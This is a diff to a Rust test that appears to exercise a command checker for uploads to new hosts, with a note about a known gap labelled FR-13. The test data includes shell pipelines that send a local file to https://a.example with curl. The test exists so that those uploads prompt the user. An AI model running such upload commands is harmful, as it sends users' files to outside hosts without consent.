@@ -55,15 +55,12 @@ fn a_large_file_to_a_new_host_asks_with_its_size_and_the_host() {
 fn todo_a_large_body_piped_from_another_command_asks() {
     let world = World::new(&[]);
     world.file("big", 65_537);
-    let command = "tar czf - big | curl --data-binary @- https://a.example";
-    let decided = world
-        .shell(command, check)
-        .map(|v| (v.source, v.decision.name()));
-    assert_eq!(
-        decided,
-        Some((Source::D4, "ask")),
-        "known gap (FR-13): {command}"
-    );
+    // `cat` pipes a size the test knows, so the ask is the one for the file itself.
+    let want = world.shell("curl --data-binary @big https://a.example", check);
+    assert!(want.is_some(), "{want:?}");
+    let command = "cat big | curl --data-binary @- https://a.example";
+    let got = world.shell(command, check);
+    assert_eq!(got, want, "known gap (FR-13): {command}");
 }
 
 #[test]
